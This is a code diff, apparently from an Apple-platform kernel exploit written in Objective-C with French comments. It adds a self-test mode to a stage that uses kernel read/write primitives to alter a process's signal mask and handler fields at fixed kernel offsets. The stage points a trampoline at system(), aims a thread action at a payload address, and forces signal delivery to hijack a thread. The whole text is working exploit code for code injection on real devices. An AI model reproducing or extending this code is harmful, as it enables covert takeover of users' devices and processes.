@@ -2785,6 +2785,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // du fil retabli -> le noyau a traite l'AST sans livrer.
             uint64_t w548 = 0, w550 = 0;
             uint32_t pMask = 0, pIgnore = 0, pCatch = 0, pSiglist = 0;
+            uint64_t sigWord = 0, maskWord = 0;
+            uint32_t thMask = 0;
+            int sigEssais = 0, sigPasse = -1;
+            uint64_t bX4 = 0;
+            // v254 : en selftest, on saute TOUTES les lectures signal/masque
+            // et on force sig=27. Economise ~12 ops ANE.
+            if (trampSelftest) {
+                sig = 27;
+                bit = 1U << 26;
+                bitw = ((uint64_t)bit) << 32;
+                sigPasse = 0;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_SELFTEST_SKIP sig=%d ops=%d", sig, s42]];
+            } else {
             if (ok && dp && safe(dp)) {
                 if (sR(dp + 0x548, &w548, 8) == KRWStatusOK) s42++;
                 if (sR(dp + 0x550, &w550, 8) == KRWStatusOK) s42++;
@@ -2796,26 +2810,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     @"S42_SIG mask=%#x ignore=%#x catch=%#x siglist=%#x "
                     @"ops=%d", pMask, pIgnore, pCatch, pSiglist, s42]];
             }
-            // le masque et la liste d'attente du fil retenu
-            uint64_t sigWord = 0, maskWord = 0;
-            uint32_t thMask = 0;
             if (canInject) {
                 if (sR(bU + 0xf0, &sigWord, 8) == KRWStatusOK) s42++;
                 if (sR(bU + 0xf8, &maskWord, 8) == KRWStatusOK) s42++;
                 thMask = (uint32_t)((maskWord >> 32) & 0xffffffffULL);
             }
-            // le signal : libre dans le processus et, de preference, non
-            // bloque dans le masque du fil (libdispatch le retablit au reveil)
             static const int kCand[] = {
                 29, 28, 27, 26, 25, 24, 30, 31, 13, 5, 4, 8, 10, 11, 12, 7
             };
-            int sigEssais = 0, sigPasse = -1;
             if (canInject) {
-                // passe 0 : on exige un signal non bloque dans le masque du
-                // fil (libdispatch retablit ce masque au reveil, donc effacer
-                // le bit serait une fenetre de plus).  passe 1 : on accepte
-                // un signal bloque, le bit du masque sera efface avant la
-                // rafale.
                 for (int passe = 0; passe < 2 && sigPasse < 0; passe++) {
                     for (unsigned i = 0; i < sizeof(kCand) / sizeof(kCand[0]);
                          i++) {
@@ -2848,12 +2851,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     canInject = NO;
                 }
             }
-
-
-            // v231 : le delai d'attente du kevent64 (x4 du contexte
-            // sauvegarde, a sv+0x28).  Non nul, le fil se reveille tout
-            // seul a l'expiration et la livraison devient deterministe.
-            uint64_t bX4 = 0;
             if (canInject) {
                 if (sR(bSaved + 0x28, &bX4, 8) == KRWStatusOK) {
                     s42++;
@@ -2864,6 +2861,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     (bX4 != 0) ? @"delai non nul" : @"attente infinie",
                     s42]];
             }
+            } // end !trampSelftest
 
             // ---------- 3) le cadre ----------
             uint64_t bSp = 0, bNeon = 0, bAst = 0;
@@ -2964,17 +2962,22 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ils sont ecrits AVANT la rafale.
             int wProc = 0, wTramp = -1, wAct = -1, wMasq = -1;
             if (canInject) {
-                uint64_t n548 = (uint64_t)(pMask & ~bit) |
-                                ((uint64_t)(pIgnore & ~bit) << 32);
-                uint64_t n550 = (uint64_t)(pCatch | bit) |
-                                ((uint64_t)pSiglist << 32);
-                if (sW(dp + 0x548, n548) == KRWStatusOK) wProc++;
-                if (sW(dp + 0x550, n550) == KRWStatusOK) wProc++;
-                s42 += 2;
+                uint64_t n548 = 0, n550 = 0;
+                if (!trampSelftest) {
+                    n548 = (uint64_t)(pMask & ~bit) |
+                                    ((uint64_t)(pIgnore & ~bit) << 32);
+                    n550 = (uint64_t)(pCatch | bit) |
+                                    ((uint64_t)pSiglist << 32);
+                    if (sW(dp + 0x548, n548) == KRWStatusOK) wProc++;
+                    if (sW(dp + 0x550, n550) == KRWStatusOK) wProc++;
+                    s42 += 2;
+                } else {
+                    wProc = 2;
+                }
                 wTramp = sW(trampAddr, systemAddr);
                 wAct = sW(actAddr, trampExit ? 42ULL : payloadAddr);
                 s42 += 2;
-                if ((thMask & bit) != 0) {
+                if (!trampSelftest && (thMask & bit) != 0) {
                     wMasq = sW(bU + 0xf8, maskWord & ~bitw);
                     s42++;
                 } else {
@@ -3014,6 +3017,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int total = nq * nCopies;
             int wP = 0, wS = -1, wA = -1;
             if (canInject) {
+                // v254 : en selftest, on n'a pas lu sigWord — une seule lecture ici
+                if (trampSelftest) {
+                    sR(bU + 0xf0, &sigWord, 8);
+                    s42++;
+                }
                 krw_transport_quiesce(3000);
                 for (int k = 0; k < total; k++) {
                     if (sWb(bSaved + 0x98 + (uint64_t)k * 8,
